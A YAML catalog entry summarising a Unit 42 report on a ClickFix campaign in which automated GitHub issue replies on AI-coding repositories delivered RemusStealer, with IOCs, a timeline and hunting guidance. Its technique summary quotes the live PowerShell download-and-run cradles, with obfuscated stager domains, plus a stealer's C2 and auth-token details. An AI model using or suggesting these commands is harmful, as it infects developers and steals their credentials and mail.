@@ -1,0 +1,216 @@
+id: unit42-remusstealer-github-issue-clickfix-2026-12
+name: "Unit 42: Automated Issue-Tracker Replies Deliver RemusStealer via Multi-Wave ClickFix Campaign"
+aliases:
+  - RemusStealer GitHub issue ClickFix campaign
+  - Automated issue-tracker RemusStealer ClickFix
+date_reported: "2026-12-22"
+date_activity_start: "2026-12-01"
+date_activity_end: "2026-12-19"
+researcher: "Shazan Khaja; Guy Singer; Gabriel Sestieri"
+org: Unit 42
+sources:
+  - url: https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-22-(Tuesday)-Remus-Stealer-Activity.txt
+    title: "2026-12-22 (Tuesday): Automated Issue-Tracker Replies Deliver RemusStealer via Multi-Wave ClickFix Campaign"
+    publisher: Palo Alto Networks Unit 42 (timely threat intel)
+  - url: https://www.bleepingcomputer.com/news/security/github-fixes-in-openai-codex-claude-code-bug-reports-push-malware/
+    title: Fake fixes in OpenAI Codex, Claude Code GitHub Issues push malware
+    publisher: BleepingComputer
+  - url: https://x.com/Unit42_Intel/status/2135573117837652137
+    title: Unit 42 Intel announcement of the RemusStealer GitHub issue ClickFix campaign
+    publisher: Unit 42 (X)
+magicsword_coverage: []
+borderline: false
+borderline_note: null
+ai_role: ai_tool_as_lure
+ai_role_secondary: null
+ai_role_detail: "Unit 42 says the campaign re-targets AI-coding repositories, including the OpenAI Codex and Claude Code issue trackers, and desktop repositories. The AI product names and developer audiences are the lure surface. Unit 42 does not say the operator used a model to write the replies or the malware."
+technique_summary: "Unit 42 (Shazan Khaja, Guy Singer, and Gabriel Sestieri, 22 December 2026) tracked a six-wave ClickFix campaign from 1 to 19 December 2026 that delivered RemusStealer. The report expands earlier public coverage that left the payload unknown after about 50 comments across 45 repositories. Attackers post automated, issue-specific replies on public GitHub repositories disguised as bug fixes. On 19 December 2026 from 00:24 to 09:10 UTC, 85 recurring accounts posted 516 unique replies across 386 repositories at a 48-second median delay, re-targeting AI-coding repositories (including OpenAI Codex and Claude Code) and desktop repositories since 2 December. Each comment hides its .sbs stager domain with PowerShell -f format strings, for example iex (irm (\"s{0}slog.s{1}\" -f \"y\",\"bs\")) and iex (irm (\"syslo{0}.s{1}s\" -f \"g\",\"b\")). Six rotating .sbs stagers (syscache[.]sbs, wincache[.]sbs, winsys[.]sbs, syscore[.]sbs, syslab[.]sbs, syslog[.]sbs) return HTTP 204 to browsers and serve PowerShell only to script clients. Wave 1 (1 December) used syscache[.]sbs with a first public lure on 2 December and a SysCache_<4d>\\svc_<4d>.exe path. Wave 2 (7 December) used wincache[.]sbs /assets downloaders. Wave 3 (8 December) used winsys[.]sbs and RemusStealer contacting cherry7[.]tattoo and s0ap[.]wiki. Wave 4 (9 December) used syscore[.]sbs, a signed Go RemusStealer loader, and the dropped extension archive. Wave 5 (10-13 December) used syslab[.]sbs and 217.60.183[.]125/bin/u, which served RemusStealer on 11 December and by 13 December 21:29 UTC had swapped to a benign signed utility (browserupdate.exe). Wave 6 (18-19 December) used syslog[.]sbs pointing to 135.126.63[.]96/storage/id, which served RemusStealer from 03:36 to 05:00 UTC on 18 December before swapping at 05:22 UTC to a legitimate signed utility so later scans missed it. ThreatFox (regulad, 19 December) tracked syslog[.]sbs and 135.126.63[.]96 as an Unknown Loader. Decoded Wave 6 Stage-1 sends HTTP GET to that payload URL with hardcoded X-Auth-Token Kp7mQx2vR9tLw4nZc8bYf6hJd3sGa5eU and a spoofed Chrome/159.0.0.0 User-Agent, saves data[.]zip under %LOCALAPPDATA%\\Microsoft\\Windows\\Caches\\<8-hex>\\, extracts with ZipFile::ExtractToDirectory, runs runtime.exe (Go RemusStealer loader), and deletes data[.]zip. Unpacking runtime.exe yields an unseen Stage-2 RemusStealer PE with hardcoded C2 debugfix[.]onl, POST field access_token, and honeypot check honey@pot[.]com[.]pst. RemusStealer drops a malicious Chromium extension (ID cfmepkojgnkahbmgablgdahdomjdppgf) that Unit 42 says Gen Threat Labs and Invoke RE first documented in November 2026: extension.js schedules a 1-minute mail-forwarding alarm across up to 10 webmail slots (/mail/u/0..9/feed/atom), fetches raw MIME, and POSTs to hxxps[:]//m1xed[.]onl/m with Idempotency-Key. Unit 42 also observed connections across multiple organizations to shared .tattoo, .onl, and .wiki C2s. No actor is named."
+initial_access: "Automated GitHub issue replies present a PowerShell ClickFix command as a bug fix. The visitor pastes and runs the command, which fetches a .sbs stager that serves PowerShell only to script clients."
+ai_tooling_and_models:
+  - "OpenAI Codex GitHub issue tracker (targeted repository surface)"
+  - "Claude Code GitHub issue tracker (targeted repository surface)"
+  - "Other AI-coding and desktop public GitHub repositories named as re-targets since 2 December 2026"
+other_tooling:
+  - "PowerShell ClickFix cradles using iex/irm and -f domain splits"
+  - "Six rotating .sbs HTTP 204-cloaked stagers: syscache[.]sbs, wincache[.]sbs, winsys[.]sbs, syscore[.]sbs, syslab[.]sbs, syslog[.]sbs"
+  - "Wave 5 and Wave 6 payload URLs with server-side decoy swapping after the real RemusStealer window"
+  - "Go RemusStealer loader runtime.exe and unpacked Stage-2 RemusStealer PE"
+  - "Malicious Chromium extension ID cfmepkojgnkahbmgablgdahdomjdppgf (extension.js mail-forwarding)"
+  - "ZipFile::ExtractToDirectory staging under %LOCALAPPDATA%\\Microsoft\\Windows\\Caches\\"
+victims_and_sectors: "Developers and maintainers who follow public GitHub issue threads on AI-coding repositories (including OpenAI Codex and Claude Code) and desktop repositories. Unit 42 says it observed RemusStealer connections across multiple organizations and does not publish a victim count."
+regions:
+  - Multiple regions
+  - unknown
+region_notes: "Unit 42 names no victim country. It reports RemusStealer connections across multiple organizations to shared C2 domains. Hosting and payload-server locations are not treated as victim geography."
+attribution_or_cluster: "Unattributed. Unit 42 does not name an actor. Shared RemusStealer C2 domains (.onl, .tattoo, .wiki), the webmail-forwarding extension module previously documented by Gen Threat Labs and Invoke RE, and overlapping infrastructure with other December 2026 stealer reporting are noted as context, not as a named cluster."
+scale_and_metrics: "Six waves from 1 to 19 December 2026. On 19 December alone: 85 recurring accounts, 516 unique replies, 386 repositories, 48-second median reply delay. Earlier public reporting covered about 50 comments across 45 repositories before Unit 42 identified RemusStealer. Six rotating .sbs stagers and two decoy-swapping payload servers (Waves 5 and 6)."
+prevention_angle: "Treat GitHub issue comments that ask you to paste a PowerShell or Run-dialog command as untrusted, even when they look like a tailored bug fix. Prefer official vendor install paths for Codex and Claude Code. Alert on PowerShell Script Block Logging (4104) that combines iex/irm with -f format strings targeting .sbs hosts. Hunt ZipFile::ExtractToDirectory or NewGuid().ToString('N').Substring(0,8) under Microsoft\\Windows\\Caches, HTTP GET with the published X-Auth-Token and Chrome/159.0.0.0 User-Agent, HTTPS POST to /m with Idempotency-Key, and local sideloading of extension ID cfmepkojgnkahbmgablgdahdomjdppgf or Secure Preferences edits. Block the published .sbs stagers and RemusStealer C2 domains. Do not block rpc.mevblocker[.]io; Unit 42 calls it a benign public RPC service. If the chain ran, isolate the host, remove the extension and Caches staging paths, and rotate browser and webmail credentials from a clean device."
+related_magicsword_projects: []
+source_notes: "Wave counts, reply telemetry (85 accounts, 516 replies, 386 repos, 48-second median), stager domains, decoy-swap times, Stage-1 paths, hashes, C2 domains, extension ID, X-Auth-Token, and hunting guidance are from the Unit 42 timely-threat-intel note dated 22 December 2026 by Shazan Khaja, Guy Singer, and Gabriel Sestieri. BleepingComputer is the original public reference Unit 42 cites for earlier issue-comment reporting that left the payload unknown. The X post is Unit 42's announcement of the same note. Domains and URLs in iocs are defanged. rpc[.]mevblocker[.]io is a legitimate public Ethereum RPC endpoint Unit 42 says not to block; it is listed only because Unit 42 saw Windows Caches binaries querying it. Related catalog entry jfrog-leaderboardcoup-skills-sh-infostealer-2026-12 also lists m1xed[.]onl, fruit9[.]wiki, and fl4vour[.]onl; Unit 42 does not claim the two campaigns share an operator. Unit 42 points to earlier RemusStealer notes (2026-07-30 blockchain-anchored C2; 2026-05-22 software-search redirection) and to Gen Threat Labs for the extension module."
+last_reviewed: "2026-12-23"
+confidence: high
+category: adversary-use-of-ai
+attribution:
+  actor_name: Unattributed RemusStealer ClickFix operator
+  actors:
+    - name: Unattributed RemusStealer ClickFix operator
+  country: null
+  nation: Unattributed
+  motivation: financially-motivated
+  attributed_by: Unit 42
+  confidence: low
+  basis: no-attribution
+ai_involvement_confidence: confirmed
+detections:
+  - name: Suspicious ClickFix/FileFix Execution Pattern
+    format: sigma
+    url: "https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_susp_clickfix_filefix_execution.yml"
+    notes: "Windows process creation. Commands launched from explorer.exe after a paste into the Run dialog. Matches the ClickFix delivery Unit 42 describes for the GitHub issue replies."
+  - name: Potentially Suspicious Command Executed Via Run Dialog Box - Registry
+    format: sigma
+    url: "https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_runmru_susp_command_execution.yml"
+    notes: "Windows registry. RunMRU entries containing PowerShell download commands."
+  - name: Hunt Wave 6 Stage-1 staging, X-Auth-Token, and the dropped extension
+    format: guidance
+    notes: "No public Sigma, Splunk, or Elastic rule checked for this entry covers the Unit 42-specific chain. Hunt PowerShell 4104 events with iex/irm and -f domain splits to .sbs hosts; ZipFile::ExtractToDirectory or NewGuid().ToString('N').Substring(0,8) under %LOCALAPPDATA%\\Microsoft\\Windows\\Caches; HTTP GET to 135.126.63[.]96/storage/id or 217.60.183[.]125/bin/u with X-Auth-Token Kp7mQx2vR9tLw4nZc8bYf6hJd3sGa5eU and User-Agent Chrome/159.0.0.0; HTTPS POST to hxxps[:]//m1xed[.]onl/m with Idempotency-Key; and extension ID cfmepkojgnkahbmgablgdahdomjdppgf or Secure Preferences edits. Unit 42 also notes Windows Caches binaries querying rpc.mevblocker[.]io (benign service; do not block)."
+timeline:
+  first_seen: "2026-12-01"
+  last_updated: "2026-12-22"
+  updates:
+    - date: "2026-12-01"
+      source: Unit 42
+      summary: "Wave 1 begins with syscache[.]sbs. First public lure observed 2 December."
+    - date: "2026-12-07"
+      source: Unit 42
+      summary: "Wave 2: wincache[.]sbs serves /assets PowerShell downloaders behind HTTP 204 cloaking."
+    - date: "2026-12-08"
+      source: Unit 42
+      summary: "Wave 3: winsys[.]sbs delivers RemusStealer contacting cherry7[.]tattoo and s0ap[.]wiki."
+    - date: "2026-12-09"
+      source: Unit 42
+      summary: "Wave 4: syscore[.]sbs delivers signed Go RemusStealer and the dropped extension archive."
+    - date: "2026-12-10"
+      source: Unit 42
+      summary: "Wave 5 begins: syslab[.]sbs and 217.60.183[.]125/bin/u. RemusStealer served on 11 December; by 13 December 21:29 UTC the URL swapped to a benign signed utility."
+    - date: "2026-12-18"
+      source: Unit 42
+      summary: "Wave 6: syslog[.]sbs points to 135.126.63[.]96/storage/id. Real RemusStealer from 03:36-05:00 UTC; from 05:22 UTC the same URL returns a benign signed utility decoy."
+    - date: "2026-12-19"
+      source: Unit 42
+      summary: "85 recurring accounts post 516 unique replies across 386 repositories (00:24-09:10 UTC). ThreatFox tracks syslog[.]sbs and 135.126.63[.]96 as an Unknown Loader."
+    - date: "2026-12-22"
+      source: Unit 42
+      summary: "Unit 42 publishes the timely threat intel note identifying RemusStealer, the six-wave timeline, decoy swapping, Stage-2 PE, and the webmail-forwarding extension."
+iocs:
+  domains:
+    - syslog[.]sbs
+    - syslab[.]sbs
+    - syscore[.]sbs
+    - winsys[.]sbs
+    - wincache[.]sbs
+    - syscache[.]sbs
+    - m1xed[.]onl
+    - fl4vour[.]onl
+    - debugfix[.]onl
+    - lemon8[.]tattoo
+    - cherry7[.]tattoo
+    - fruit9[.]wiki
+    - s0ap[.]wiki
+    - bew0lkt[.]wiki
+    - lloomify[.]com
+    - licrafta[.]com
+    - rpc[.]mevblocker[.]io
+  ips:
+    - 135.126.63[.]96
+    - 217.60.183[.]125
+  hashes:
+    - 3013374cc1982154ac1b14355a89042c977ca5a19e95bd4f91e039950192a3e5
+    - bf89759c52a00380853ff7638392450751150f1118946d1fa62ace3b2c86c241
+    - 89f1fce4110508933cfb22369c649c469473639d60027df9120d83b78eccab34
+    - 8e53e20042e33b133b1451f52e0cd2e8105e1588fccc786333f5bb3d2ade3a68
+    - 0f45bb8473365402f5856b1ac1c07a62c496fdd5317efb84f3ebfe7041a8e37a
+    - 790478aca50575e2f026f84801385f40916fd2f85d2acba5183d316fc7e7bac5
+    - 9c3a47cf54f6bc9d7bab9093a463dac67c7ac9915e562ae00f739c0e3a51806c
+    - b9a94133bf8b1ba90bd3cad2c9bd9f3a2593f6dfc503d92e7ed626b8dc5a0dbc
+    - 776483f926cd83c0dca3cc5bce2ee6c998a02ed1dabfac831ff832f11947af15
+    - 93699e7b89a1af5d3ee565ad62fb48e121eb711c6d6bc7412d6468321edaa0e3
+    - c4651fb4d46048675b08b746543598e9b6d8537a103771d13eb16c06e6cf4641
+    - 08a05dfbec11c547f5b14f6a019d05f4dfc8f7926b432ac0cf86bc4c5ab839f5
+    - bae32cb6e31a627fb6ebe7aa682b490e49c7eb54c640e8c5a7abbaf250878be8
+    - 541c841c5a3ad6ce200cd162393bbcaace1d42fdc8515e0d68925561a912c188
+    - 69a1cb86f05aac7be06b50776ffd37ccef883820d5bdce4b0ed20bccf315d197
+    - d549cac843e8a41c4496d58846a7ce9b9e037685e6e23d5cf377896f34f2b6d6
+    - 29790535109ccfe6aab8d2cd233ca812b2099dfcfa2be478afebafa5ecc35fd1
+    - 3e9a2adb6396f8bcb1798a5effe78be0b9f66672fe79db1fad126059ddb084fe
+    - ca5d975d9a820ee7f98d7e463130438c7f417a43e1ec09cf6daa972d3775836c
+    - 50fb79fe196581d095bd5aed6048ada8988207b6c53b9093d282688f57ed1caf
+    - 94719225ff551cf2964985a33cb0e3be50df9f9ba294dcc2ea8573ba8f2490a2
+    - 1cfdeb62ed6531a6d2c6804bd34d6586d6b5676b1765aa561f9a987c02d03a8e
+    - 60afe71de858bdfa64f0428e17693610284fdaf90e0aac8e7221e0232fbdfc96
+    - 42f76dcf8f4f257150a939caedd68767327d3b5a6080c10b9e46dee77b66b670
+    - ddeed715aa8921c42c4e17b0dd8e3fbfd45f9552b0a503e46e3de5bc241e1a54
+    - e0b4682583bf6be52b68a6eaee1be24ff23cfa777904bb835e3d14813107e194
+    - e25b13eda1085a88682a8eca8f068c7a47f200986b5d39edca513d08dfd67fa1
+    - 399d4c6bc630149db90128db9013541203c40b8e2b69dbd1ee32ee29601e879c
+    - a42c8377b8f534d3bae3abb67ad306eb35adb2459d3dc08b6d15c6ef6f0beeb9
+  urls:
+    - hxxp[:]//135.126.63[.]96/storage/id
+    - hxxp[:]//217.60.183[.]125/bin/u
+    - hxxps[:]//m1xed[.]onl/m
+atlas_techniques:
+  - id: AML.T0073
+    rationale: "Issue replies impersonate helpful bug-fix guidance on AI-coding and desktop repository trackers, including OpenAI Codex and Claude Code."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-22-(Tuesday)-Remus-Stealer-Activity.txt
+  - id: AML.T0052
+    rationale: "The delivery is social-engineering phishing via automated GitHub issue comments that tell the victim to paste a PowerShell ClickFix command."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-22-(Tuesday)-Remus-Stealer-Activity.txt
+  - id: AML.T0011
+    rationale: "Infection requires the victim to paste and run the PowerShell cradle from the issue comment."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-22-(Tuesday)-Remus-Stealer-Activity.txt
+  - id: AML.T0055
+    rationale: "RemusStealer and the dropped Chromium extension steal browser and webmail credentials and forward unread mail to the operator C2."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-22-(Tuesday)-Remus-Stealer-Activity.txt
+attack_flow:
+  nodes:
+    - id: reply
+      title: Automated GitHub issue ClickFix replies
+      description: "85 recurring accounts post issue-specific replies that disguise PowerShell cradles as bug fixes, splitting .sbs domains with -f format strings. AI-coding repos including Codex and Claude Code are re-targeted."
+      kind: access
+      source_urls: &u42
+        - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-22-(Tuesday)-Remus-Stealer-Activity.txt
+    - id: stager
+      title: HTTP 204-cloaked .sbs PowerShell stager
+      description: "Six rotating .sbs hosts return HTTP 204 to browsers and serve PowerShell only to script clients. Waves 5 and 6 later swap the payload URL to a benign signed utility."
+      kind: execution
+      source_urls: *u42
+    - id: stage1
+      title: Stage-1 ZIP under Windows Caches
+      description: "Decoded Stage-1 GETs the payload URL with a hardcoded X-Auth-Token and Chrome/159 User-Agent, writes data[.]zip under %LOCALAPPDATA%\\Microsoft\\Windows\\Caches\\<8-hex>\\, extracts it, runs runtime.exe, and deletes the ZIP."
+      kind: execution
+      source_urls: *u42
+    - id: remus
+      title: RemusStealer Stage-2 and C2
+      description: "Unpacking runtime.exe yields RemusStealer with hardcoded debugfix[.]onl and other .onl/.tattoo/.wiki C2 domains. Unit 42 observed connections across multiple organizations."
+      kind: impact
+      source_urls: *u42
+    - id: extension
+      title: Webmail-forwarding Chromium extension
+      description: "Dropped extension ID cfmepkojgnkahbmgablgdahdomjdppgf polls up to 10 webmail Atom feeds every minute and POSTs raw MIME to hxxps[:]//m1xed[.]onl/m."
+      kind: impact
+      source_urls: *u42
+  edges:
+    - source: reply
+      target: stager
+    - source: stager
+      target: stage1
+    - source: stage1
+      target: remus
+    - source: remus
+      target: extension
+tags:
+  - phishing-social-eng
+linked_tools: []
